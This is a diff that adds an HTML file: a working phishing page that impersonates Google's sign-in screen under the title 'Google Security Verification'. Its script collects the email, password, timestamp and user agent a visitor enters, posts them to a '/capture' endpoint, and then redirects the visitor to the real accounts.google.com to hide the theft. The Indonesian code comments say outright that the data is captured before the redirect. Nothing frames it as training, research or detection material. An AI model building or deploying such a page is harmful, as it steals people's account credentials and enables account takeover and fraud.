@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Security Verification</title>
+    <style>
+        body {
+            font-family: 'Arial', sans-serif;
+            background: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            background: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+        }
+        .google-logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .google-logo img {
+            width: 75px;
+            height: 75px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        .login-btn {
+            width: 100%;
+            padding: 12px;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        .login-btn:hover {
+            background: #1669d6;
+        }
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            color: #5f6368;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="google-logo">
+            <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMjQiIGhlaWdodD0iMjQiIHZpZXdCb3g9IjAgMCAyNCAyNCIgZmlsbD0ibm9uZSIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIj4KPHBhdGggZD0iTTIyLjU2IDI0SDEuNDRDMDAuNjUgMjQgMCAyMy4zNSAwIDIyLjU2VjEuNDRDMCAwLjY1IDAuNjUgMCAxLjQ0IDBIMjIuNTZDMTkuMzkgMCAyNCA0LjYxIDI0IDEwLjI0QzI0IDE3LjM5IDE4LjQ5IDI0IDIyLjU2IDI0WiIgZmlsbD0iIzQyODVGNCIvPgo8cGF0aCBkPSJNMTYuODIgMTIuMjRIMTIuNDlWMTQuNzRIMTUuMjRDMTUuMDggMTUuOTcgMTMuNzggMTcuNDQgMTIuNDkgMTcuNDRDMTEuMDkgMTcuNDQgOS44OCAxNi4yMyA5Ljg4IDE0LjgzQzkuODggMTMuNDMgMTEuMDkgMTIuMjIgMTIuNDkgMTIuMjJDMTMuMDIgMTIuMjIgMTMuNDkgMTIuMzkgMTMuODYgMTIuN0wxNS4zNSAxMS4zMkMxNC42NSAxMC42NyAxMy42OCAxMC4yNCAxMi40OSAxMC4yNEMxMC4xMiAxMC4yNCA4LjE4IDEyLjE4IDguMTggMTQuODNDOC4xOCAxNy40OCAxMC4xMiAxOS40MiAxMi40OSAxOS40MkMxNC44NyAxOS40MiAxNi44MiAxNy40OCAxNi44MiAxNC44M0MxNi44MiAxMy45MyAxNi42MiAxMy4wOSAxNi44MiAxMi4yNFoiIGZpbGw9IndoaXRlIi8+Cjwvc3ZnPgo=" alt="Google">
+        </div>
+        <h2 style="text-align: center; margin-bottom: 30px;">Sign in</h2>
+        <p style="text-align: center; color: #5f6368; margin-bottom: 20px;">to continue to Google Services</p>
+        
+        <form id="loginForm">
+            <div class="input-group">
+                <input type="email" id="email" placeholder="Email or phone" required>
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Enter your password" required>
+            </div>
+            <button type="submit" class="login-btn">Next</button>
+        </form>
+        
+        <div class="footer">
+            <a href="#" style="color: #1a73e8; text-decoration: none;">Forgot password?</a>
+            <p style="margin-top: 10px;">Not your computer? Use Guest mode to sign in privately.</p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            // Kirim data ke server
+            fetch('/capture', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    email: email,
+                    password: password,
+                    timestamp: new Date().toISOString(),
+                    user_agent: navigator.userAgent
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                // Redirect ke Google asli setelah capture
+                window.location.href = 'https://accounts.google.com';
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                window.location.href = 'https://accounts.google.com';
+            });
+        });
+    </script>
+</body>
+</html>
